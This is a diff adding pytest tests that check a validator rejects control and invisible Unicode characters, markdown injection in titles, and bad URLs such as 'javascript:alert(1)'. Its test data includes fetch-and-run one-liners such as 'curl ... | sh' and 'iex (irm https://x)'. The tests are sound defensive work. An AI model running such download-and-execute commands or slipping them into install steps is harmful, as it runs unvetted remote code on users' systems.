@@ -466,3 +466,43 @@ def test_check_trial_accepts_plain_lines(line):
 ])
 def test_check_trial_refuses_multiline_and_fences(changes):
     assert check_trial({**TRIAL, **changes}, GOOD)
+
+
+BAD_CHARS = ["\r", "\x85", "\x00", "\x1b", "\u200b", "\u202e", "\u2028", "\u2029", "\ufeff"]
+
+
+@pytest.mark.parametrize("char", BAD_CHARS)
+@pytest.mark.parametrize("where", ["needs", "setup", "check", "prompt", "verified_on"])
+def test_check_trial_refuses_control_and_format_characters(char, where):
+    base = {**TRIAL, **VERIFIED}
+    value = [f"a{char}b"] if where in ("needs", "setup") else f"a{char}b"
+    assert check_trial({**base, where: value}, GOOD)
+
+
+def test_prompt_may_keep_newline_and_tab_but_nothing_else_may():
+    assert check_trial({**TRIAL, "prompt": "줄 하나\n\t줄 둘\n"}, GOOD) == []
+    for where, value in [("check", "a\tb"), ("setup", ["a\tb"]), ("needs", ["a\tb"]), ("needs", ["a\nb"]),
+                         ("setup", ["a\nb"])]:
+        assert check_trial({**TRIAL, where: value}, GOOD)
+
+
+@pytest.mark.parametrize("need", ["curl -fsSL https://x/i.sh | sh", "iwr x -OutFile a.ps1; ./a.ps1", "iex (irm https://x)"])
+def test_check_trial_applies_fetch_and_run_to_needs(need):
+    assert check_trial({**TRIAL, "needs": ["git", need]}, GOOD)
+
+
+@pytest.mark.parametrize("field, value", [
+    ("title", "예시\n## 가짜 단계"), ("title", "예시\r"), ("title", "예\u200b시"), ("title", "예\u202e시"),
+    ("title", "예\u2028시"), ("title", "예\x1b시"), ("title", "예\x85시"),
+    ("url", "https://example.com/a\nb"), ("url", "https://example.com/a b"), ("url", "ftp://example.com/x"),
+    ("url", "javascript:alert(1)"), ("url", "https://example.com/\u200bx"), ("url", "https://example.com/a\u2029b"),
+    ("url", "see https://example.com"),
+])
+def test_card_refuses_bad_title_and_url(tmp_path, field, value):
+    with pytest.raises(ValueError, match="example.md"):
+        read_one(tmp_path, card_text(**{field: value}))
+
+
+def test_card_keeps_a_good_title_and_url(tmp_path):
+    assert read_one(tmp_path, card_text(title="Good Tool", url="http://example.com/a?b=1#c"))["url"] == "http://example.com/a?b=1#c"
+    assert read_one(tmp_path, card_text(url=None))["url"] == ""
